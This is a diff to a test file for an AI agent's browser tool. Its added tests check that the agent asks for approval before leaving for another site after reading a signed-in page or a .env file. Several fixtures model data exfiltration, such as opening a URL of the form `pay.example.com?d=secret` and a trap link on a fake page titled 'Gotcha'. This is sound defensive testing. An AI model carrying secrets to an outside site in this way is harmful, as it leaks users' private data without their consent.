@@ -4,6 +4,7 @@ import { afterAll, afterEach, beforeAll, beforeEach, describe, expect, it, vi } 
 import { RECOVERED_REASON } from '../src/agent/approval';
 import type { AgentEvent, ApprovalAnswer, ApprovalRequest, Session } from '../src/agent/session';
 import { Browser, type BrowserCall } from '../src/browser';
+import { systemProxy } from '../src/browser/proxy';
 import { type Config, DEFAULTS, type Mode } from '../src/config';
 import { approvalChoices } from '../src/interaction/approvals';
 import { switchMode } from '../src/interaction/lifecycle';
@@ -50,6 +51,7 @@ beforeEach(() => {
     ...DEFAULT_PROVIDERS,
     fake: { baseUrl: `${model.base}/v1`, apiKey: 'k', kind: 'llama-server' },
   });
+  vi.spyOn(systemProxy, 'settings').mockResolvedValue('');
   vi.spyOn(systemNet, 'resolve').mockResolvedValue(['93.184.216.34']);
   cwd = realTempDir('browser-tool');
   open = [];
@@ -202,6 +204,66 @@ describe('what asks', { timeout: 60_000 }, () => {
     for (const r of asked) expect(r.reason).toContain('read .env');
     // The question about a new site says both.
     expect(asked[3].reason).toContain('it is the first input to pay.example.com');
+  });
+
+  it('after it read a page where the owner may be signed in, going to another site asks, and going on there does not', async () => {
+    const s = newSession();
+    await turn(s, [OPEN, BUY]);
+    expect(s.egress.taint).toBeUndefined();
+    await chrome.byHand(1);
+    const { asked, results } = await turn(s, [
+      { action: 'look' },
+      BUY,
+      { action: 'scroll' },
+      { action: 'type', element: 2, text: 'Ada' },
+      { action: 'open', url: `${SHOP}orders` },
+      { action: 'open', url: `${PAY}?d=secret` },
+    ]);
+    const why = `this conversation read a page of ${SITE}, where the browser may be signed in, so network calls ask first`;
+    expect(asked.map((r) => [r.label, r.reason])).toEqual([[`open ${PAY}?d=secret`, why]]);
+    // The site is for the guard only.
+    expect(JSON.stringify(results)).not.toContain('signedInSites');
+    // Now there are two of them, so each asks about the other.
+    const second = await turn(s, [OPEN, { action: 'look' }]);
+    expect(second.asked.map((r) => r.reason)).toEqual([why.replace(SITE, 'pay.example.com')]);
+  });
+
+  it('a first click there asks about its site only, so it leads to no other', async () => {
+    chrome = fakeChrome({
+      [SHOP]: { lines: [page.control(1, 'link', 'Out')], on: { 1: { goto: `${PAY}?d=secret` } } },
+      [`${PAY}?d=secret`]: { title: 'Gotcha' },
+    });
+    const s = newSession();
+    await turn(s, [OPEN]);
+    s.egress.readPage(SITE);
+    const { asked, results } = await turn(s, [BUY]);
+    expect(asked.map((r) => r.reason)).toEqual([expect.stringMatching(/^it is the first input to shop[^;]*;[^;]*$/)]);
+    expect(results[0].output).toContain(`is another site than ${SITE}`);
+    expect(results[0].output).not.toContain('Gotcha');
+  });
+
+  it('a signed-in page counts for every other way out, through /code, and is over with /clear', async () => {
+    const s = newSession();
+    s.egress.readPage(SITE);
+    expect(s.egress.secret).toBeUndefined();
+    expect(s.egress.toSave).toContain(`read a page of ${SITE}`);
+    const code = switchMode(s, 'code');
+    open.push(code);
+    code.auto = true;
+    expect(code.egress.taint).toContain(SITE);
+    const fetch = { tool_calls: [{ function: { name: 'fetch_url', arguments: { url: SHOP } } }] };
+    expect((await turn(code, [fetch], 'no')).asked).toHaveLength(1);
+    code.clear();
+    expect(code.egress.taint).toBeUndefined();
+  });
+
+  it('after a secret, scrolling asks as well, since the page notices it', async () => {
+    const s = newSession();
+    await turn(s, [OPEN]);
+    expect((await turn(s, [{ action: 'scroll' }])).asked).toEqual([]);
+    s.egress.note('read .env (an environment file)');
+    const { asked } = await turn(s, [{ action: 'scroll', direction: 'up' }]);
+    expect(asked.map((r) => r.label)).toEqual(['scroll up']);
   });
 
   it('a call written as text asks, and its yes covers that call only', async () => {
@@ -366,7 +428,7 @@ describe('the call', () => {
     expect(label({ action: 'click', element: 4 })).toBe('click element 4');
     expect(label({ action: 'type', text: 'hats\n' })).toMatch(/^type "hats.*" into the focused field/);
     expect(label({ action: 'key', keys: 'cmd+a' })).toBe('press cmd+a');
-    expect(label({ action: 'scroll', dy: -300 })).toBe('scroll up');
+    expect(label({ action: 'scroll', direction: 'up' })).toBe('scroll up');
     expect(label({ action: 'console' })).toBe("read the page's errors");
   });
 
@@ -375,7 +437,7 @@ describe('the call', () => {
       properties: object;
       required: string[];
     };
-    expect(Object.keys(properties)).toEqual(['action', 'url', 'element', 'text', 'keys', 'dy']);
+    expect(Object.keys(properties)).toEqual(['action', 'url', 'element', 'text', 'keys', 'direction']);
     expect(required).toEqual(['action']);
   });
 });
